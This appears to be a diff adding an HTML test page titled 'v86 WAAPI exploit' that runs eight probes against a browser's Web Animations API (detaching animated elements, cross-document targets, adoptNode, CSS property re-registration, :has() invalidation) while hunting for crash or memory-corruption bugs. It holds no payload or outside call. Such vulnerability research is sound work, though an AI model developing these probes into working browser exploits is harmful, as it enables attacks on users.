@@ -1,0 +1,314 @@
+<!DOCTYPE html>
+<html><head><title>v86 WAAPI exploit</title>
+<style>
+body{background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap}
+#arena{position:absolute;left:-9999px;top:0;width:200px;height:200px;overflow:hidden}
+</style>
+</head><body>
+<div id="arena"></div>
+<div id="out"></div>
+<script>
+var log = '';
+function p(s) { log += s + '\n'; document.getElementById('out').textContent = log; }
+p('BUILD:v86 WAAPI exploitation angles');
+var arena = document.getElementById('arena');
+
+// T1: Remove element, keep animation running, re-attach to DOM
+// The animation system might try to use stale renderer data
+p('=== T1: remove + reattach during anim ===');
+(function() {
+  var d = document.createElement('div');
+  d.style.cssText = 'width:50px;height:50px;background:red';
+  arena.appendChild(d);
+
+  var anim = d.animate([
+    { transform: 'translateX(0)', opacity: 1, width: '50px' },
+    { transform: 'translateX(200px)', opacity: 0, width: '200px' }
+  ], { duration: 2000, iterations: Infinity });
+
+  var cycles = 0;
+  function cycle() {
+    cycles++;
+    if (cycles > 20) { p('T1: survived ' + cycles + ' cycles'); return; }
+    if (d.parentNode) {
+      arena.removeChild(d);
+      // Force style calc while removed
+      var cs = getComputedStyle(d);
+      void cs.transform;
+      void cs.opacity;
+    }
+    // Re-attach after short delay — animation still running
+    setTimeout(function() {
+      arena.appendChild(d);
+      void d.offsetWidth; // force layout
+      var cs2 = getComputedStyle(d);
+      void cs2.transform;
+      setTimeout(cycle, 10);
+    }, 5);
+  }
+  setTimeout(cycle, 50);
+})();
+
+// T2: Multiple animations, remove, re-attach to DIFFERENT parent
+p('=== T2: reattach to different parent ===');
+(function() {
+  var container1 = document.createElement('div');
+  container1.style.cssText = 'position:relative;width:100px;height:100px';
+  var container2 = document.createElement('div');
+  container2.style.cssText = 'position:absolute;width:100px;height:100px;top:50px';
+  arena.appendChild(container1);
+  arena.appendChild(container2);
+
+  var d = document.createElement('div');
+  d.style.cssText = 'width:30px;height:30px;background:blue';
+  container1.appendChild(d);
+
+  // Multiple animation types simultaneously
+  var a1 = d.animate([{ transform: 'scale(1)' }, { transform: 'scale(2)' }], { duration: 500, iterations: Infinity });
+  var a2 = d.animate([{ opacity: 1 }, { opacity: 0 }], { duration: 300, iterations: Infinity });
+  var a3 = d.animate([{ backgroundColor: 'blue' }, { backgroundColor: 'red' }], { duration: 400, iterations: Infinity });
+
+  var swaps = 0;
+  function swap() {
+    swaps++;
+    if (swaps > 30) {
+      p('T2: survived ' + swaps + ' swaps');
+      arena.removeChild(container1);
+      arena.removeChild(container2);
+      return;
+    }
+    var parent = d.parentNode;
+    var newParent = (parent === container1) ? container2 : container1;
+    parent.removeChild(d);
+    // Animation still running...
+    newParent.appendChild(d);
+    void d.offsetWidth;
+    setTimeout(swap, 8);
+  }
+  setTimeout(swap, 100);
+})();
+
+// T3: CSS.registerProperty — change syntax while animating
+p('=== T3: registerProperty type confusion ===');
+(function() {
+  try {
+    CSS.registerProperty({ name: '--test-len', syntax: '<length>', inherits: false, initialValue: '0px' });
+    p('T3: registered --test-len as <length>');
+  } catch(e) { p('T3: register err: ' + e.message.substring(0,40)); }
+
+  var d = document.createElement('div');
+  d.style.cssText = 'width:50px;height:50px;background:green;--test-len:0px';
+  arena.appendChild(d);
+
+  // Animate the registered property
+  var anim = d.animate([
+    { '--test-len': '0px' },
+    { '--test-len': '100px' }
+  ], { duration: 500, iterations: Infinity });
+
+  setTimeout(function() {
+    // Try to re-register with different syntax (should fail but let's see)
+    try {
+      CSS.registerProperty({ name: '--test-len', syntax: '<color>', inherits: false, initialValue: 'red' });
+      p('T3: RE-REGISTERED as <color>!');
+    } catch(e) { p('T3: re-register blocked: ' + e.message.substring(0,40)); }
+
+    // Set the property to a value that would be valid as color but not length
+    d.style.setProperty('--test-len', 'blue');
+    void d.offsetWidth;
+    p('T3: set --test-len to "blue", computed=' + getComputedStyle(d).getPropertyValue('--test-len'));
+
+    anim.cancel();
+    arena.removeChild(d);
+    p('T3: done');
+  }, 200);
+})();
+
+// T4: Animate, remove, change element structure, re-attach
+// If animation caches DOM structure info...
+p('=== T4: structural change during anim ===');
+(function() {
+  var d = document.createElement('div');
+  d.style.cssText = 'width:100px;height:100px;background:#333;display:flex';
+  for (var i = 0; i < 5; i++) {
+    var c = document.createElement('div');
+    c.style.cssText = 'flex:1;background:hsl(' + (i*72) + ',80%,50%)';
+    c.textContent = '' + i;
+    d.appendChild(c);
+  }
+  arena.appendChild(d);
+
+  // Animate the parent
+  var anim = d.animate([
+    { width: '100px', height: '100px' },
+    { width: '200px', height: '50px' }
+  ], { duration: 1000, iterations: Infinity });
+
+  setTimeout(function() {
+    // Remove from DOM
+    arena.removeChild(d);
+    // Completely change internal structure while animation runs
+    while (d.firstChild) d.removeChild(d.firstChild);
+    d.style.display = 'grid';
+    d.style.gridTemplateColumns = 'repeat(3, 1fr)';
+    for (var i = 0; i < 9; i++) {
+      var c = document.createElement('span');
+      c.textContent = 'G' + i;
+      d.appendChild(c);
+    }
+    // Re-attach with completely different structure
+    arena.appendChild(d);
+    void d.offsetWidth;
+    p('T4: restructured + reattached during anim');
+
+    setTimeout(function() {
+      anim.cancel();
+      arena.removeChild(d);
+      p('T4: cleaned up');
+    }, 500);
+  }, 200);
+})();
+
+// T5: KeyframeEffect target swap to element in different document
+p('=== T5: cross-document target ===');
+(function() {
+  var d = document.createElement('div');
+  d.style.cssText = 'width:50px;height:50px;background:yellow';
+  arena.appendChild(d);
+
+  var effect = new KeyframeEffect(d, [
+    { transform: 'rotate(0deg)' },
+    { transform: 'rotate(360deg)' }
+  ], { duration: 500, iterations: Infinity });
+  var anim = new Animation(effect, document.timeline);
+  anim.play();
+
+  setTimeout(function() {
+    // Create a separate document
+    var doc2 = document.implementation.createHTMLDocument('other');
+    var d2 = doc2.createElement('div');
+    doc2.body.appendChild(d2);
+
+    // Try swapping target to element in another document
+    try {
+      effect.target = d2;
+      p('T5: target swapped to other document element');
+      p('T5: anim state=' + anim.playState);
+      p('T5: target doc === document: ' + (effect.target.ownerDocument === document));
+
+      // Force animation update
+      anim.currentTime = 100;
+      p('T5: set currentTime, state=' + anim.playState);
+    } catch(e) { p('T5: cross-doc err: ' + e.message.substring(0,50)); }
+
+    anim.cancel();
+    arena.removeChild(d);
+  }, 200);
+})();
+
+// T6: Animate + adoptNode (move to different document) while animation runs
+p('=== T6: adoptNode during animation ===');
+(function() {
+  var d = document.createElement('div');
+  d.style.cssText = 'width:50px;height:50px;background:purple';
+  arena.appendChild(d);
+
+  var anim = d.animate([
+    { transform: 'translateY(0)', opacity: 1 },
+    { transform: 'translateY(100px)', opacity: 0 }
+  ], { duration: 1000, iterations: Infinity });
+
+  setTimeout(function() {
+    var doc2 = document.implementation.createHTMLDocument('');
+    // adoptNode moves the element to another document
+    var adopted = doc2.adoptNode(d);
+    p('T6: adopted, ownerDoc changed: ' + (adopted.ownerDocument !== document));
+    p('T6: anim state=' + anim.playState);
+    p('T6: effect target === adopted: ' + (anim.effect.target === adopted));
+
+    // Try to force style calc on adopted element with animation from original document
+    try {
+      doc2.body.appendChild(adopted);
+      p('T6: appended to doc2 body');
+      anim.currentTime = 500;
+      p('T6: set currentTime, state=' + anim.playState);
+    } catch(e) { p('T6: err: ' + e.message.substring(0,50)); }
+
+    // Bring it back
+    try {
+      var back = document.adoptNode(adopted);
+      arena.appendChild(back);
+      void back.offsetWidth;
+      p('T6: re-adopted back, anim state=' + anim.playState);
+    } catch(e) { p('T6: re-adopt err: ' + e.message.substring(0,50)); }
+
+    anim.cancel();
+  }, 200);
+})();
+
+// T7: Race condition — getAnimations during rapid add/remove
+p('=== T7: getAnimations race ===');
+(function() {
+  var results = [];
+  for (var round = 0; round < 10; round++) {
+    var d = document.createElement('div');
+    d.style.cssText = 'width:10px;height:10px;background:white;display:inline-block';
+    arena.appendChild(d);
+    d.animate([{ opacity: 1 }, { opacity: 0 }], { duration: 50, iterations: Infinity });
+    d.animate([{ transform: 'scale(1)' }, { transform: 'scale(2)' }], { duration: 70, iterations: Infinity });
+    arena.removeChild(d);
+    // Immediately query animations on removed element
+    var ga = d.getAnimations();
+    results.push(ga.length);
+  }
+  p('T7: getAnimations on removed: ' + results.join(','));
+})();
+
+// T8: CSS :has() invalidation during animation removal
+p('=== T8: :has() + animation ===');
+(function() {
+  var style = document.createElement('style');
+  style.textContent = '.hasparent:has(.animated) { background: lime !important; } .hasparent:has(.animated:hover) { background: red !important; }';
+  document.head.appendChild(style);
+
+  var parent = document.createElement('div');
+  parent.className = 'hasparent';
+  parent.style.cssText = 'width:100px;height:100px;background:#333';
+  arena.appendChild(parent);
+
+  var child = document.createElement('div');
+  child.className = 'animated';
+  child.style.cssText = 'width:50px;height:50px';
+  parent.appendChild(child);
+
+  child.animate([{ opacity: 1 }, { opacity: 0 }], { duration: 200, iterations: Infinity });
+
+  p('T8: parent bg=' + getComputedStyle(parent).backgroundColor);
+
+  setTimeout(function() {
+    // Remove animated child — :has() must invalidate parent
+    parent.removeChild(child);
+    void parent.offsetWidth;
+    p('T8: after remove child, parent bg=' + getComputedStyle(parent).backgroundColor);
+
+    // Re-add
+    parent.appendChild(child);
+    void parent.offsetWidth;
+    p('T8: after re-add, parent bg=' + getComputedStyle(parent).backgroundColor);
+
+    // Rapid toggle
+    for (var i = 0; i < 20; i++) {
+      if (child.parentNode) parent.removeChild(child);
+      else parent.appendChild(child);
+    }
+    void parent.offsetWidth;
+    p('T8: after 20 toggles, parent bg=' + getComputedStyle(parent).backgroundColor);
+
+    document.head.removeChild(style);
+    arena.removeChild(parent);
+    p('T8: done');
+  }, 100);
+})();
+
+setTimeout(function() { p('=== ALL DONE ==='); }, 3000);
+</script></body></html>
